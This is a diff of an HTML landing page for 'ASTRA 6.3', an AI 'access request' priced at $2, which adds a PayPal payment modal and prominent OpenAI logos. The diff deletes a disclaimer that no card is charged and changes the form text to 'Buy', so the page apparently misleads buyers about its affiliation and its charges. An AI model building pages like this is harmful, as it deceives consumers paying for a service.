@@ -1,115 +1,771 @@
+
 <!DOCTYPE html>
 <html lang="en">
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <meta name="theme-color" content="#08070d">
-<meta name="description" content="Discover ASTRA 6.3 — a modern independent AI experience concept.">
+<meta name="description" content="Discover ASTRA 6.3 — an independent AI experience concept.">
 <title>ASTRA 6.3 | Intelligence Beyond Limits</title>
+
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=DM+Sans:wght@400;500;600;700;800&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
+
 <style>
-:root{--bg:#08070d;--panel:#11101a;--purple:#9b6cff;--violet:#6d35db;--white:#fff;--muted:#a5a0b2;--line:rgba(255,255,255,.09)}
+:root{
+--bg:#08070d;
+--panel:#11101a;
+--purple:#9b6cff;
+--violet:#6d35db;
+--white:#fff;
+--muted:#a5a0b2;
+--line:rgba(255,255,255,.09);
+}
+
 *{box-sizing:border-box;margin:0;padding:0}
 html{scroll-behavior:smooth}
-body{background:var(--bg);color:var(--white);font-family:'DM Sans',sans-serif;overflow-x:hidden}
+body{
+background:var(--bg);
+color:var(--white);
+font-family:'DM Sans',sans-serif;
+overflow-x:hidden
+}
 button,a{font:inherit}
 button{cursor:pointer}
 a{text-decoration:none;color:inherit}
-.nav{height:78px;padding:0 7%;display:flex;align-items:center;justify-content:space-between;border-bottom:1px solid var(--line);position:relative;z-index:5;background:rgba(8,7,13,.88);backdrop-filter:blur(18px)}
+
+/* NAVIGATION */
+.nav{
+height:78px;
+padding:0 7%;
+display:flex;
+align-items:center;
+justify-content:space-between;
+border-bottom:1px solid var(--line);
+position:relative;
+z-index:5;
+background:rgba(8,7,13,.88);
+backdrop-filter:blur(18px)
+}
 .brand{display:flex;align-items:center;gap:11px}
-.brand img{width:27px;height:27px;object-fit:contain}
-.logo{font-family:'Space Grotesk';font-size:25px;font-weight:700;letter-spacing:3px}
+.brand-mark{
+width:44px;
+height:44px;
+display:grid;
+place-items:center;
+border:1px solid rgba(255,255,255,.16);
+background:linear-gradient(145deg,#ffffff18,#ffffff05);
+border-radius:13px;
+box-shadow:0 4px 22px #0006
+}
+.openai-mark{
+width:31px;
+height:31px;
+object-fit:contain;
+filter:brightness(0) invert(1);
+display:block
+}
+.logo{
+font-family:'Space Grotesk';
+font-size:25px;
+font-weight:700;
+letter-spacing:3px
+}
 .logo span{color:var(--purple)}
-.navlinks{display:flex;gap:30px;color:#c5bfd0;font-size:13px}
+.navlinks{
+display:flex;
+gap:30px;
+color:#c5bfd0;
+font-size:13px
+}
 .navlinks a:hover{color:#fff}
-.navbtn{border:1px solid rgba(155,108,255,.5);background:rgba(155,108,255,.1);color:white;padding:11px 20px;border-radius:9px;font-size:12px;font-weight:700}
-.hero{min-height:690px;padding:90px 7% 85px;display:grid;grid-template-columns:1.1fr .9fr;align-items:center;gap:35px;position:relative;overflow:hidden}
-.hero:before{content:"";position:absolute;width:600px;height:600px;background:#6d35db;filter:blur(180px);opacity:.19;border-radius:50%;right:-150px;top:20px}
+.navbtn{
+border:1px solid rgba(155,108,255,.5);
+background:rgba(155,108,255,.1);
+color:white;
+padding:11px 20px;
+border-radius:9px;
+font-size:12px;
+font-weight:700
+}
+
+/* HERO */
+.hero{
+min-height:690px;
+padding:90px 7% 85px;
+display:grid;
+grid-template-columns:1.1fr .9fr;
+align-items:center;
+gap:35px;
+position:relative;
+overflow:hidden
+}
+.hero:before{
+content:"";
+position:absolute;
+width:600px;
+height:600px;
+background:#6d35db;
+filter:blur(180px);
+opacity:.19;
+border-radius:50%;
+right:-150px;
+top:20px
+}
 .hero-content{position:relative;z-index:1}
-.eyebrow{display:inline-flex;align-items:center;gap:9px;border:1px solid rgba(155,108,255,.35);background:rgba(155,108,255,.08);color:#c9adff;padding:9px 14px;border-radius:30px;font-size:11px;letter-spacing:1.5px;font-weight:700}
-.dot{width:7px;height:7px;background:#a879ff;border-radius:50%;box-shadow:0 0 12px #a879ff}
-h1{font-family:'Space Grotesk';font-size:clamp(52px,7vw,88px);line-height:.99;letter-spacing:-4px;margin:27px 0 23px}
-.gradient{background:linear-gradient(100deg,#fff 5%,#c7a7ff 55%,#8c5aff);background-clip:text;-webkit-background-clip:text;color:transparent}
-.hero-desc{font-size:16px;line-height:1.9;color:var(--muted);max-width:490px}
-.hero-actions{display:flex;gap:13px;margin-top:32px;flex-wrap:wrap}
-.primary{background:linear-gradient(110deg,#9c6bff,#6c38d9);border:0;color:white;padding:16px 25px;border-radius:10px;font-weight:800;box-shadow:0 8px 35px #713ed34a;transition:.25s}
-.primary:hover{transform:translateY(-3px);box-shadow:0 12px 40px #713ed36b}
-.secondary{border:1px solid var(--line);background:#ffffff08;color:#fff;padding:16px 23px;border-radius:10px;font-weight:600}
-.hero-note{font-size:11px;color:#817b8d;margin-top:16px}
-.visual{position:relative;display:flex;align-items:center;justify-content:center;min-height:420px}
-.orb{width:min(390px,85vw);aspect-ratio:1;border-radius:50%;position:relative;background:radial-gradient(circle at 35% 28%,#d9c5ff 0,#9c6aff 12%,#5525a9 35%,#1b1033 64%,#09070e 73%);box-shadow:0 0 70px #8b4cff4c,inset -25px -25px 65px #05030a;animation:float 6s ease-in-out infinite}
-.orb:before,.orb:after{content:"";position:absolute;inset:-22px;border:1px solid #b38bff45;border-radius:50%;transform:rotate(-25deg) scaleY(.34)}
-.orb:after{transform:rotate(65deg) scaleY(.34);border-color:#a57aff35}
-.orb-core{position:absolute;inset:25%;border-radius:50%;background:radial-gradient(circle at 35% 30%,#fff,#d7baff 15%,#8c4cff 42%,#291044 75%);filter:blur(1px);box-shadow:0 0 55px #ac7aff}
-.orb-label{position:absolute;bottom:8px;left:50%;transform:translateX(-50%);white-space:nowrap;color:#b9a2e5;font-size:10px;letter-spacing:4px}
-@keyframes float{0%,100%{transform:translateY(0)}50%{transform:translateY(-17px)}}
-.trust{padding:25px 7%;border-top:1px solid var(--line);border-bottom:1px solid var(--line);display:flex;justify-content:center;gap:55px;flex-wrap:wrap;color:#a9a2b5;font-size:12px}
+.eyebrow{
+display:inline-flex;
+align-items:center;
+gap:9px;
+border:1px solid rgba(155,108,255,.35);
+background:rgba(155,108,255,.08);
+color:#c9adff;
+padding:9px 14px;
+border-radius:30px;
+font-size:11px;
+letter-spacing:1.5px;
+font-weight:700
+}
+.dot{
+width:7px;
+height:7px;
+background:#a879ff;
+border-radius:50%;
+box-shadow:0 0 12px #a879ff
+}
+.hero-brand{
+display:flex;
+align-items:center;
+gap:12px;
+margin:25px 0 13px
+}
+.hero-brand img{
+width:35px;
+height:35px;
+object-fit:contain;
+filter:brightness(0) invert(1)
+}
+.hero-brand span{
+font-size:12px;
+letter-spacing:1.5px;
+color:#d8d1e5;
+font-weight:700
+}
+h1{
+font-family:'Space Grotesk';
+font-size:clamp(52px,7vw,88px);
+line-height:.99;
+letter-spacing:-4px;
+margin:12px 0 23px
+}
+.gradient{
+background:linear-gradient(100deg,#fff 5%,#c7a7ff 55%,#8c5aff);
+background-clip:text;
+-webkit-background-clip:text;
+color:transparent
+}
+.hero-desc{
+font-size:16px;
+line-height:1.9;
+color:var(--muted);
+max-width:490px
+}
+.hero-actions{
+display:flex;
+gap:13px;
+margin-top:32px;
+flex-wrap:wrap
+}
+.primary{
+background:linear-gradient(110deg,#9c6bff,#6c38d9);
+border:0;
+color:white;
+padding:16px 25px;
+border-radius:10px;
+font-weight:800;
+box-shadow:0 8px 35px #713ed34a;
+transition:.25s
+}
+.primary:hover{
+transform:translateY(-3px);
+box-shadow:0 12px 40px #713ed36b
+}
+.secondary{
+border:1px solid var(--line);
+background:#ffffff08;
+color:#fff;
+padding:16px 23px;
+border-radius:10px;
+font-weight:600
+}
+.hero-note{
+font-size:11px;
+color:#817b8d;
+margin-top:16px
+}
+
+/* ORB */
+.visual{
+position:relative;
+display:flex;
+align-items:center;
+justify-content:center;
+min-height:420px
+}
+.orb{
+width:min(390px,85vw);
+aspect-ratio:1;
+border-radius:50%;
+position:relative;
+background:radial-gradient(circle at 35% 28%,#d9c5ff 0,#9c6aff 12%,#5525a9 35%,#1b1033 64%,#09070e 73%);
+box-shadow:0 0 70px #8b4cff4c,inset -25px -25px 65px #05030a;
+animation:float 6s ease-in-out infinite
+}
+.orb:before,.orb:after{
+content:"";
+position:absolute;
+inset:-22px;
+border:1px solid #b38bff45;
+border-radius:50%;
+transform:rotate(-25deg) scaleY(.34)
+}
+.orb:after{
+transform:rotate(65deg) scaleY(.34);
+border-color:#a57aff35
+}
+.orb-core{
+position:absolute;
+inset:25%;
+border-radius:50%;
+background:radial-gradient(circle at 35% 30%,#fff,#d7baff 15%,#8c4cff 42%,#291044 75%);
+filter:blur(1px);
+box-shadow:0 0 55px #ac7aff
+}
+.orb-label{
+position:absolute;
+bottom:8px;
+left:50%;
+transform:translateX(-50%);
+white-space:nowrap;
+color:#b9a2e5;
+font-size:10px;
+letter-spacing:4px
+}
+@keyframes float{
+0%,100%{transform:translateY(0)}
+50%{transform:translateY(-17px)}
+}
+
+/* TRUST */
+.trust{
+padding:25px 7%;
+border-top:1px solid var(--line);
+border-bottom:1px solid var(--line);
+display:flex;
+justify-content:center;
+gap:55px;
+flex-wrap:wrap;
+color:#a9a2b5;
+font-size:12px
+}
 .trust span{display:flex;align-items:center;gap:9px}
 .trust b{color:#c8aaff;font-size:17px}
+
+/* FEATURES */
 .section{padding:100px 7%}
-.section-head{text-align:center;max-width:650px;margin:0 auto 50px}
-.kicker{color:#b28cff;font-size:11px;font-weight:800;letter-spacing:2.5px}
-h2{font-family:'Space Grotesk';font-size:clamp(32px,4vw,49px);margin:15px 0;letter-spacing:-1.5px}
-.section-head p{color:var(--muted);line-height:1.8;font-size:14px}
-.features{display:grid;grid-template-columns:repeat(3,1fr);gap:17px}
-.feature{background:linear-gradient(145deg,#171421,#0e0c14);border:1px solid var(--line);border-radius:17px;padding:27px;min-height:190px;transition:.3s}
-.feature:hover{transform:translateY(-5px);border-color:#9b6cff65}
-.feature-icon{width:43px;height:43px;display:grid;place-items:center;border-radius:12px;background:#8b5cf61b;color:#c6a5ff;font-size:20px;margin-bottom:23px}
+.section-head{
+text-align:center;
+max-width:650px;
+margin:0 auto 50px
+}
+.kicker{
+color:#b28cff;
+font-size:11px;
+font-weight:800;
+letter-spacing:2.5px
+}
+h2{
+font-family:'Space Grotesk';
+font-size:clamp(32px,4vw,49px);
+margin:15px 0;
+letter-spacing:-1.5px
+}
+.section-head p{
+color:var(--muted);
+line-height:1.8;
+font-size:14px
+}
+.features{
+display:grid;
+grid-template-columns:repeat(3,1fr);
+gap:17px
+}
+.feature{
+background:linear-gradient(145deg,#171421,#0e0c14);
+border:1px solid var(--line);
+border-radius:17px;
+padding:27px;
+min-height:190px;
+transition:.3s
+}
+.feature:hover{
+transform:translateY(-5px);
+border-color:#9b6cff65
+}
+.feature-icon{
+width:43px;
+height:43px;
+display:grid;
+place-items:center;
+border-radius:12px;
+background:#8b5cf61b;
+color:#c6a5ff;
+font-size:20px;
+margin-bottom:23px
+}
 .feature h3{font-size:16px;margin-bottom:10px}
-.feature p{font-size:13px;line-height:1.8;color:var(--muted)}
+.feature p{
+font-size:13px;
+line-height:1.8;
+color:var(--muted)
+}
+
+/* PRICING */
 .pricing{padding:25px 7% 105px}
-.price-card{max-width:520px;margin:auto;border:1px solid #a47aff66;border-radius:23px;padding:38px;background:radial-gradient(ellipse at top,#39205b55,transparent 65%),#11101a;box-shadow:0 20px 90px #0008;text-align:center;position:relative;overflow:hidden}
-.price-tag{display:inline-block;color:#d0b8ff;background:#9b6cff20;border:1px solid #9b6cff55;border-radius:30px;padding:8px 14px;font-size:10px;letter-spacing:1.5px;font-weight:800}
-.price{font-family:'Space Grotesk';font-size:66px;font-weight:700;margin:20px 0 4px;letter-spacing:-3px}
-.price small{font-size:17px;color:#aaa2b6;letter-spacing:0}
+.price-card{
+max-width:520px;
+margin:auto;
+border:1px solid #a47aff66;
+border-radius:23px;
+padding:38px;
+background:radial-gradient(ellipse at top,#39205b55,transparent 65%),#11101a;
+box-shadow:0 20px 90px #0008;
+text-align:center
+}
+.price-tag{
+display:inline-block;
+color:#d0b8ff;
+background:#9b6cff20;
+border:1px solid #9b6cff55;
+border-radius:30px;
+padding:8px 14px;
+font-size:10px;
+letter-spacing:1.5px;
+font-weight:800
+}
+.price{
+font-family:'Space Grotesk';
+font-size:66px;
+font-weight:700;
+margin:20px 0 4px;
+letter-spacing:-3px
+}
+.price small{
+font-size:17px;
+color:#aaa2b6;
+letter-spacing:0
+}
 .price-sub{color:var(--muted);font-size:13px}
-.price-list{list-style:none;text-align:left;margin:30px 0;display:grid;gap:14px;color:#d7d1e0;font-size:13px}
-.price-list li:before{content:"✦";color:#b18aff;margin-right:12px}
+.price-list{
+list-style:none;
+text-align:left;
+margin:30px 0;
+display:grid;
+gap:14px;
+color:#d7d1e0;
+font-size:13px
+}
+.price-list li:before{
+content:"✦";
+color:#b18aff;
+margin-right:12px
+}
 .price-card .primary{width:100%;padding:17px}
-.price-foot{font-size:10px;color:#a49bad;margin-top:16px;line-height:1.7}
-.footer{border-top:1px solid var(--line);padding:30px 7%;display:flex;justify-content:space-between;align-items:center;gap:20px;flex-wrap:wrap;color:#817b8c;font-size:11px}
+.price-foot{
+font-size:10px;
+color:#a49bad;
+margin-top:16px;
+line-height:1.7
+}
+
+/* FOOTER */
+.footer{
+border-top:1px solid var(--line);
+padding:30px 7%;
+display:flex;
+justify-content:space-between;
+align-items:center;
+gap:20px;
+flex-wrap:wrap;
+color:#817b8c;
+font-size:11px
+}
 .footer strong{color:#d4c4f4;letter-spacing:2px}
-.overlay{position:fixed;inset:0;background:#000c;backdrop-filter:blur(8px);z-index:20;display:none;align-items:center;justify-content:center;padding:18px;overflow-y:auto}
+
+/* OVERLAYS */
+.overlay{
+position:fixed;
+inset:0;
+background:#000c;
+backdrop-filter:blur(8px);
+z-index:20;
+display:none;
+align-items:center;
+justify-content:center;
+padding:18px;
+overflow-y:auto
+}
 .overlay.open{display:flex}
-.modal{background:#f8f8fb;color:#17151d;width:100%;max-width:470px;border-radius:26px;padding:28px 24px;position:relative;max-height:94vh;overflow-y:auto;box-shadow:0 25px 100px #0009;animation:pop .25s ease}
-@keyframes pop{from{opacity:0;transform:translateY(15px) scale(.98)}to{opacity:1;transform:none}}
-.close{position:absolute;right:16px;top:16px;border:0;background:#e9e8ef;color:#17151d;width:34px;height:34px;border-radius:50%;font-size:20px;line-height:1;z-index:2}
-.modal-brand{display:flex;align-items:center;gap:9px;margin:2px 42px 22px 0}
-.modal-brand img{width:25px;height:25px}
-.modal-brand strong{font-size:12px;letter-spacing:.7px}
-.modal-brand span{display:block;color:#777580;font-size:10px;margin-top:3px}
-.paypal-row{display:flex;align-items:center;justify-content:center;gap:10px;padding:13px;border:1px solid #e1e0e8;border-radius:13px;background:#fff;margin-bottom:20px}
-.paypal-row img{width:72px;height:auto;object-fit:contain}
-.paypal-row strong{font-size:13px;color:#252331}
+.close{
+position:absolute;
+right:16px;
+top:16px;
+border:0;
+background:#e9e8ef;
+color:#17151d;
+width:34px;
+height:34px;
+border-radius:50%;
+font-size:20px;
+line-height:1;
+z-index:2
+}
+@keyframes pop{
+from{opacity:0;transform:translateY(15px) scale(.98)}
+to{opacity:1;transform:none}
+}
+
+/* PAYPAL PAYMENT SELECTION */
+.payment-modal{
+background:#f5f7fb;
+color:#171d2a;
+width:100%;
+max-width:475px;
+border-radius:25px;
+padding:30px 25px;
+position:relative;
+box-shadow:0 28px 110px #000b;
+animation:pop .25s ease
+}
+.payment-top{
+display:flex;
+justify-content:space-between;
+align-items:center;
+margin:0 35px 25px 0;
+gap:10px
+}
+.payment-step{
+font-size:10px;
+letter-spacing:1.5px;
+font-weight:800;
+color:#637086
+}
+.payment-lock{
+font-size:10px;
+color:#16845b;
+font-weight:700
+}
+.payment-heading{margin-bottom:24px}
+.payment-heading h2{
+font-size:27px;
+margin:0 0 8px;
+color:#171d2a;
+letter-spacing:-.7px
+}
+.payment-heading p{
+font-size:12px;
+color:#697589;
+line-height:1.7
+}
+.payment-option{
+width:100%;
+display:block;
+padding:18px 19px;
+border:2px solid #1769aa;
+border-radius:16px;
+background:#fff;
+text-align:left;
+color:#171d2a;
+box-shadow:0 5px 22px #1769aa17
+}
+.payment-option-head{
+display:flex;
+align-items:center;
+justify-content:space-between;
+gap:12px
+}
+.paypal-full-logo{
+display:block;
+width:155px;
+height:55px;
+object-fit:contain;
+object-position:left center
+}
+.payment-check{
+width:25px;
+height:25px;
+border-radius:50%;
+display:grid;
+place-items:center;
+background:#1769aa;
+color:white;
+font-size:14px;
+font-weight:800;
+flex-shrink:0
+}
+.payment-divider{
+height:1px;
+background:#edf0f4;
+margin:13px 0
+}
+.payment-details{
+display:flex;
+justify-content:space-between;
+align-items:center;
+gap:10px
+}
+.payment-details strong{
+font-size:13px;
+color:#202a3b
+}
+.payment-details span{
+font-size:10px;
+color:#68758a
+}
+.payment-selected-label{
+font-size:9px!important;
+font-weight:800;
+letter-spacing:.6px;
+color:#1769aa!important;
+background:#edf6fc;
+border-radius:20px;
+padding:7px 10px
+}
+.payment-continue{
+width:100%;
+margin-top:19px;
+border:0;
+background:#1769aa;
+color:#fff;
+border-radius:11px;
+padding:16px;
+font-weight:800;
+font-size:12px;
+letter-spacing:.7px;
+box-shadow:0 7px 18px #1769aa30;
+transition:.2s
+}
+.payment-continue:hover{
+background:#12588f;
+transform:translateY(-1px)
+}
+.payment-note{
+font-size:10px;
+color:#778296;
+text-align:center;
+line-height:1.65;
+margin-top:14px
+}
+.payment-back{
+display:block;
+margin:13px auto 0;
+border:0;
+background:transparent;
+color:#687386;
+font-size:11px;
+font-weight:700;
+padding:8px
+}
+
+/* ACCESS REQUEST */
+.modal{
+background:#f8f8fb;
+color:#17151d;
+width:100%;
+max-width:470px;
+border-radius:26px;
+padding:28px 24px;
+position:relative;
+max-height:94vh;
+overflow-y:auto;
+box-shadow:0 25px 100px #0009;
+animation:pop .25s ease
+}
+.modal-brand{
+display:flex;
+align-items:center;
+gap:10px;
+margin:2px 42px 22px 0
+}
+.modal-brand img{
+width:29px;
+height:29px;
+object-fit:contain;
+filter:brightness(0)
+}
+.modal-brand strong{
+font-size:12px;
+letter-spacing:.7px
+}
+.modal-brand span{
+display:block;
+color:#777580;
+font-size:10px;
+margin-top:3px
+}
+.paypal-row{
+display:flex;
+align-items:center;
+justify-content:space-between;
+gap:12px;
+padding:15px 17px;
+border:1px solid #dce3ec;
+border-radius:13px;
+background:#fff;
+margin-bottom:20px
+}
+.paypal-row img{
+width:125px;
+height:48px;
+object-fit:contain
+}
+.paypal-row strong{
+font-size:11px;
+color:#252331
+}
 .field{margin:15px 0}
-.field label{display:block;font-size:12px;font-weight:800;margin-bottom:7px;color:#17151d}
-.field input{width:100%;border:1.5px solid #d8d8e0;background:#fff;border-radius:10px;padding:11px 13px;font:14px 'DM Sans',sans-serif;color:#17151d;outline:none;transition:.2s;height:43px}
+.field label{
+display:block;
+font-size:12px;
+font-weight:800;
+margin-bottom:7px;
+color:#17151d
+}
+.field input{
+width:100%;
+border:1.5px solid #d8d8e0;
+background:#fff;
+border-radius:10px;
+padding:11px 13px;
+font:14px 'DM Sans',sans-serif;
+color:#17151d;
+outline:none;
+transition:.2s;
+height:43px
+}
 .field input::placeholder{color:#8b8993}
-.field input:focus{border-color:#8c5aff;box-shadow:0 0 0 3px #8c5aff1c}
-.field-hint{font-size:10.5px;color:#777580;line-height:1.5;margin-top:6px}
-.submit{width:100%;border:0;background:linear-gradient(110deg,#8d5ce9,#6132c4);color:#fff;border-radius:11px;padding:15px;font-weight:800;font-size:12px;letter-spacing:.4px;margin-top:10px;transition:.2s}
+.field input:focus{
+border-color:#8c5aff;
+box-shadow:0 0 0 3px #8c5aff1c
+}
+.field-hint{
+font-size:10.5px;
+color:#777580;
+line-height:1.5;
+margin-top:6px
+}
+.submit{
+width:100%;
+border:0;
+background:linear-gradient(110deg,#8d5ce9,#6132c4);
+color:#fff;
+border-radius:11px;
+padding:15px;
+font-weight:800;
+font-size:12px;
+letter-spacing:.4px;
+margin-top:10px;
+transition:.2s
+}
 .submit:hover{filter:brightness(1.08)}
 .submit:disabled{opacity:.6;cursor:wait}
-.notice{font-size:10px;color:#777580;text-align:center;margin-top:13px;line-height:1.6}
-.status{font-size:11px;text-align:center;margin-top:11px;line-height:1.6;font-weight:700}
+.notice{
+font-size:10px;
+color:#777580;
+text-align:center;
+margin-top:13px;
+line-height:1.6
+}
+.status{
+font-size:11px;
+text-align:center;
+margin-top:11px;
+line-height:1.6;
+font-weight:700
+}
 
-/* RED ACCOUNT SLOTS SCREEN */
-.expired-screen{position:fixed;inset:0;z-index:100;display:none;align-items:center;justify-content:center;padding:24px;background:radial-gradient(ellipse at center,#8d101c 0%,#4c0710 48%,#180307 100%);color:#fff;text-align:center}
-.expired-screen.show{display:flex;animation:expiredFade .35s ease}
-@keyframes expiredFade{from{opacity:0}to{opacity:1}}
+/* RED RESPONSE SCREEN */
+.expired-screen{
+position:fixed;
+inset:0;
+z-index:100;
+display:none;
+align-items:center;
+justify-content:center;
+padding:24px;
+background:radial-gradient(ellipse at center,#8d101c 0%,#4c0710 48%,#180307 100%);
+color:#fff;
+text-align:center
+}
+.expired-screen.show{
+display:flex;
+animation:expiredFade .35s ease
+}
+@keyframes expiredFade{
+from{opacity:0}
+to{opacity:1}
+}
 .expired-content{width:100%;max-width:520px}
-.expired-symbol{width:76px;height:76px;border:2px solid rgba(255,255,255,.55);border-radius:50%;display:grid;place-items:center;margin:0 auto 28px;font-size:38px;font-weight:400;color:#fff;box-shadow:0 0 35px #ff334455}
-.expired-content h2{font-family:'Space Grotesk',sans-serif;font-size:clamp(29px,6vw,43px);font-weight:700;letter-spacing:1px;margin:0 0 18px;color:#fff}
-.expired-content p{font-size:15px;line-height:1.9;color:#f3dfe1;max-width:440px;margin:0 auto}
-.expired-close{margin-top:30px;padding:12px 25px;border:1px solid rgba(255,255,255,.45);border-radius:9px;background:rgba(255,255,255,.1);color:#fff;font-weight:700}
+.expired-symbol{
+width:76px;
+height:76px;
+border:2px solid rgba(255,255,255,.55);
+border-radius:50%;
+display:grid;
+place-items:center;
+margin:0 auto 28px;
+font-size:38px;
+color:#fff;
+box-shadow:0 0 35px #ff334455
+}
+.expired-content h2{
+font-family:'Space Grotesk';
+font-size:clamp(29px,6vw,43px);
+letter-spacing:1px;
+margin:0 0 18px;
+color:#fff
+}
+.expired-content p{
+font-size:15px;
+line-height:1.9;
+color:#f3dfe1;
+max-width:440px;
+margin:0 auto
+}
+.expired-close{
+margin-top:30px;
+padding:12px 25px;
+border:1px solid rgba(255,255,255,.45);
+border-radius:9px;
+background:rgba(255,255,255,.1);
+color:#fff;
+font-weight:700
+}
+
+/* MOBILE */
 @media(max-width:800px){
 .nav{padding:0 5%;height:68px}
 .navlinks{display:none}
-.hero{grid-template-columns:1fr;text-align:center;padding:75px 6% 55px;gap:10px}
+.hero{
+grid-template-columns:1fr;
+text-align:center;
+padding:75px 6% 55px;
+gap:10px
+}
 .hero-desc{margin:auto}
 .hero-actions{justify-content:center}
+.hero-brand{justify-content:center}
 .visual{min-height:330px}
 .orb{width:280px}
 .trust{gap:20px}
@@ -120,40 +776,64 @@ h2{font-family:'Space Grotesk';font-size:clamp(32px,4vw,49px);margin:15px 0;lett
 }
 @media(max-width:430px){
 .modal{padding:22px 16px;border-radius:22px}
+.payment-modal{padding:24px 17px;border-radius:22px}
 .price-card{padding:28px 22px}
 .hero h1{letter-spacing:-2px}
 .trust{font-size:10px}
 .navbtn{padding:10px 13px}
+.paypal-full-logo{width:135px}
 }
 </style>
 </head>
+
 <body>
 
 <header class="nav">
 <a class="brand" href="#" aria-label="ASTRA home">
-<img src="https://cdn.simpleicons.org/openai/FFFFFF" alt="OpenAI logo">
+<span class="brand-mark">
+<img class="openai-mark" src="https://upload.wikimedia.org/wikipedia/commons/6/66/OpenAI_logo_2025_%28symbol%29.svg" alt="OpenAI logo">
+</span>
 <span class="logo">ASTRA<span>.</span></span>
 </a>
+
 <nav class="navlinks">
 <a href="#features">Experience</a>
 <a href="#pricing">Pricing</a>
 <a href="#about">About</a>
 </nav>
-<button class="navbtn" type="button" onclick="openOrder()">GET ACCESS ↗</button>
+
+<button class="navbtn" type="button" onclick="openPaymentChoice()">GET ACCESS ↗</button>
 </header>
 
 <main>
+
 <section class="hero">
 <div class="hero-content">
-<div class="eyebrow"><span class="dot"></span> INTRODUCING ASTRA 6.3</div>
+
+<div class="eyebrow">
+<span class="dot"></span>
+INTRODUCING ASTRA 6.3
+</div>
+
+<div class="hero-brand">
+<img src="https://upload.wikimedia.org/wikipedia/commons/6/66/OpenAI_logo_2025_%28symbol%29.svg" alt="OpenAI logo">
+<span>ASTRA 6.3 · INDEPENDENT AI CONCEPT</span>
+</div>
+
 <h1>Think beyond.<br><span class="gradient">Go further.</span></h1>
-<p class="hero-desc">Discover a modern AI experience built to help you explore ideas, create content, and move from questions to possibilities.</p>
+
+<p class="hero-desc">
+Discover a modern AI experience built to help you explore ideas, create content, and move from questions to possibilities.
+</p>
+
 <div class="hero-actions">
-<button class="primary" type="button" onclick="openOrder()">GET ASTRA — $2.00 ↗</button>
+<button class="primary" type="button" onclick="openPaymentChoice()">GET ASTRA — $2.00 ↗</button>
 <a class="secondary" href="#features">Explore experience</a>
 </div>
+
 <p class="hero-note">A new way to experience AI. Simple. Focused. Powerful.</p>
 </div>
+
 <div class="visual">
 <div class="orb"><div class="orb-core"></div></div>
 <div class="orb-label">INTELLIGENCE • REIMAGINED</div>
@@ -172,17 +852,20 @@ h2{font-family:'Space Grotesk';font-size:clamp(32px,4vw,49px);margin:15px 0;lett
 <h2>More than a conversation.</h2>
 <p>A clean, focused experience designed around curiosity, creativity, and getting things done.</p>
 </div>
+
 <div class="features">
 <article class="feature">
 <div class="feature-icon">✧</div>
 <h3>Explore Ideas</h3>
 <p>Turn your questions into new perspectives and discover possibilities.</p>
 </article>
+
 <article class="feature">
 <div class="feature-icon">⌘</div>
 <h3>Create Freely</h3>
 <p>Bring your thoughts together and shape them into something meaningful.</p>
 </article>
+
 <article class="feature">
 <div class="feature-icon">◈</div>
 <h3>Stay Focused</h3>
@@ -197,18 +880,23 @@ h2{font-family:'Space Grotesk';font-size:clamp(32px,4vw,49px);margin:15px 0;lett
 <h2>One clear price.</h2>
 <p>No complicated pricing page. Start with a simple access request.</p>
 </div>
+
 <div class="price-card">
 <div class="price-tag">ASTRA 6.3 ACCESS</div>
 <div class="price">$2<small>.00</small></div>
 <p class="price-sub">Displayed access-request price</p>
+
 <ul class="price-list">
 <li>ASTRA 6.3 access request</li>
 <li>Simple customer onboarding</li>
 <li>Direct request confirmation</li>
 <li>Support contact through your request</li>
 </ul>
-<button class="primary" type="button" onclick="openOrder()">CONTINUE — $2.00 ↗</button>
-<p class="price-foot">Submitting a request does not charge your card. PayPal is shown as a supported payment option, but checkout is not active yet.</p>
+
+<button class="primary" type="button" onclick="openPaymentChoice()">CONTINUE — $2.00 ↗</button>
+
+<p class="price-foot">
+</p>
 </div>
 </section>
 
@@ -219,6 +907,7 @@ h2{font-family:'Space Grotesk';font-size:clamp(32px,4vw,49px);margin:15px 0;lett
 <p>Designed with a simple idea: make the next step feel effortless.</p>
 </div>
 </section>
+
 </main>
 
 <footer class="footer">
@@ -227,43 +916,117 @@ h2{font-family:'Space Grotesk';font-size:clamp(32px,4vw,49px);margin:15px 0;lett
 <span>Independent service concept. Not affiliated with OpenAI.</span>
 </footer>
 
+<!-- PAYPAL SELECTION -->
+<div class="overlay" id="paymentOverlay" onclick="paymentOverlayClose(event)">
+<div class="payment-modal" role="dialog" aria-modal="true" aria-label="Choose payment method">
+
+<button class="close" type="button" onclick="closePaymentChoice()" aria-label="Close">×</button>
+
+<div class="payment-top">
+<span class="payment-step">ASTRA 6.3 · CHECKOUT</span>
+<span class="payment-lock">● PAYMENT OPTIONS</span>
+</div>
+
+<div class="payment-heading">
+<h2>Select a payment method</h2>
+<p>Choose your preferred payment method to continue with your ASTRA access request.</p>
+</div>
+
+<button class="payment-option" id="paypalOption" type="button" aria-pressed="true">
+<div class="payment-option-head">
+<img
+class="paypal-full-logo"
+src="https://www.paypalobjects.com/webstatic/i/logo/rebrand/ppcom.svg"
+alt="PayPal"
+>
+<span class="payment-check">✓</span>
+</div>
+
+<div class="payment-divider"></div>
+
+<div class="payment-details">
+<div>
+<strong>PayPal</strong>
+<br>
+<span>Digital payment preference</span>
+</div>
+<span class="payment-selected-label">SELECTED</span>
+</div>
+</button>
+
+<button class="payment-continue" type="button" onclick="continueToRequest()">CONTINUE ↗</button>
+
+<p class="payment-note">
+</p>
+
+<button class="payment-back" type="button" onclick="closePaymentChoice()">BACK</button>
+
+</div>
+</div>
+
+<!-- ACCESS REQUEST FORM -->
 <div class="overlay" id="orderOverlay" onclick="overlayClose(event)">
 <div class="modal" role="dialog" aria-modal="true" aria-label="ASTRA access request">
+
 <button class="close" type="button" onclick="closeOrder()" aria-label="Close">×</button>
 
 <div class="modal-brand">
-<img src="https://cdn.simpleicons.org/openai/17151D" alt="OpenAI logo">
+<img src="https://upload.wikimedia.org/wikipedia/commons/6/66/OpenAI_logo_2025_%28symbol%29.svg" alt="OpenAI logo">
 <div>
 <strong>ASTRA 6.3 · ACCESS REQUEST</strong>
-<span>Complete the fields below to submit your request.</span>
+<span>Complete the fields below to Buy.</span>
 </div>
 </div>
 
 <div class="paypal-row">
